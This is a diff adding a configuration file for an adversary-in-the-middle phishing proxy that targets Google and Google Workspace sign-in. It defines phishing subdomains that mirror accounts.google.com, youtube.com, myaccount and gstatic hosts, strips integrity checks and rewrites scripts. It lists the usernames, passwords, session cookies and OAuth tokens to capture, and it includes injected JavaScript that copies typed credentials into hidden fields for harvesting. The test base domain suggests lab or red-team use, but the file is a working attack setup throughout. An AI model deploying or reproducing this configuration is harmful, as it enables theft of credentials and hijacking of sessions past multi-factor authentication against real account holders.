@@ -1,0 +1,201 @@
+# Google Workspace / consumer Google Accounts.
+#
+# Host verification (checked at runtime):
+#   accounts.google.com/            -> 302 /ServiceLogin?...   (landing = /ServiceLogin)
+#   accounts.google.com/ServiceLogin -> 302 /v3/signin/identifier?...
+#   accounts.youtube.com/           -> 404 at root; it is a SetSID endpoint
+#   myaccount.google.com/           -> 302 /intro -> google.com/account/about
+#   ssl.gstatic.com/                -> 404 at root; asset host only
+#   www.gstatic.com/                -> 404 at root; asset host only (images 200)
+#
+# Cookie gotcha: Google issues BOTH `__Host-` and `__Secure-` prefixed
+# cookies. `__Host-1PLSID` / `__Host-GAPS` must keep Path=/ and Secure and
+# must NOT carry a Domain (browsers reject the cookie outright otherwise);
+# `__Secure-1PSID` / `__Secure-3PSID` must keep a Domain. The proxy handles
+# both per-prefix rules in cookies.js; this file only lists what to capture.
+
+name: google
+target_domain: google.com
+
+base_domain: aitm.test
+
+proxy_hosts:
+  - phish_sub: accounts
+    orig_sub: accounts
+    domain: google.com
+    landing: /ServiceLogin
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  - phish_sub: yt
+    orig_sub: accounts
+    domain: youtube.com
+    landing: /accounts/SetSID
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
+  - phish_sub: myaccount
+    orig_sub: myaccount
+    domain: google.com
+    landing: /intro
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  - phish_sub: ssl
+    orig_sub: ssl
+    domain: gstatic.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  - phish_sub: www
+    orig_sub: www
+    domain: gstatic.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+auth_urls:
+  - /signin/v2/
+  - /v3/signin/
+  - /ServiceLogin
+  - /account/challenge
+  - /_/AccountsSignin
+
+credential_keys:
+  username: identifier
+  password: Passwd
+
+capture:
+  # --- username -------------------------------------------------------------
+  - name: username
+    kind: credential
+    where: body_form
+    path: identifier
+    transform: [trim]
+
+  # The v3 flow posts the identifier as `Email` on some entry points.
+  - name: username
+    kind: credential
+    where: body_form
+    path: Email
+    transform: [trim]
+
+  # ---- password ------------------------------------------------------------
+  - name: password
+    kind: credential
+    where: body_form
+    path: Passwd
+
+  - name: password
+    kind: credential
+    where: body_form
+    path: password
+
+  # `hiddenPassword` is the JS-filled field on the v3 challenge page.
+  - name: password
+    kind: credential
+    where: body_form
+    path: hiddenPassword
+
+  # --- session cookies ------------------------------------------------------
+  # __Host- twins: per RFC 6265bis these are host-only and the jar keeps them
+  # host-only. Captured here so the exporter sees them either way.
+  - name: __Host-1PLSID
+    kind: cookie
+    where: cookie
+    path: __Host-1PLSID
+
+  - name: __Host-GAPS
+    kind: cookie
+    where: cookie
+    path: __Host-GAPS
+
+  - name: SAPISID
+    kind: cookie
+    where: cookie
+    path: SAPISID
+
+  - name: __Secure-1PSID
+    kind: cookie
+    where: cookie
+    path: __Secure-1PSID
+
+  - name: __Secure-3PSID
+    kind: cookie
+    where: cookie
+    path: __Secure-3PSID
+
+  # ACCOUNT_CHOOSER holds the multi-account list; it is how a captured session
+  # enumerates the other accounts on the tenant.
+  - name: ACCOUNT_CHOOSER
+    kind: cookie
+    where: cookie
+    path: ACCOUNT_CHOOSER
+
+  - name: SID
+    kind: cookie
+    where: cookie
+    path: SID
+
+  - name: HSID
+    kind: cookie
+    where: cookie
+    path: HSID
+
+  - name: SSID
+    kind: cookie
+    where: cookie
+    path: SSID
+
+  # --- token in JSON bodies -------------------------------------------------
+  - name: refresh_token
+    kind: token
+    where: body_json
+    path: refresh_token
+
+  - name: access_token
+    kind: token
+    where: body_json
+    path: access_token
+
+  - name: id_token
+    kind: token
+    where: body_json
+    path: id_token
+
+inject_js: |
+  (function () {
+    if (window.__aitmBound) return;
+    window.__aitmBound = true;
+    // Google's v3 sign-in submits through a JS controller rather than a plain
+    // form, so mirror the fields onto a hidden form on submit. The proxy's
+    // body_form extractor then sees `identifier`/`Passwd` exactly as a plain
+    // form would have sent them.
+    document.addEventListener('submit', function (e) {
+      try {
+        var form = e.target;
+        var id = form.querySelector('[name="identifier"], [name="Email"]');
+        var pw = form.querySelector('[name="Passwd"], [name="password"], [name="hiddenPassword"]');
+        if (id && id.value) {
+          var a = document.createElement('input');
+          a.type = 'hidden'; a.name = 'identifier'; a.value = id.value;
+          form.appendChild(a);
+        }
+        if (pw && pw.value) {
+          var b = document.createElement('input');
+          b.type = 'hidden'; b.name = 'Passwd'; b.value = pw.value;
+          form.appendChild(b);
+        }
+      } catch (err) { /* never break the page over capture */ }
+    }, true);
+  })();
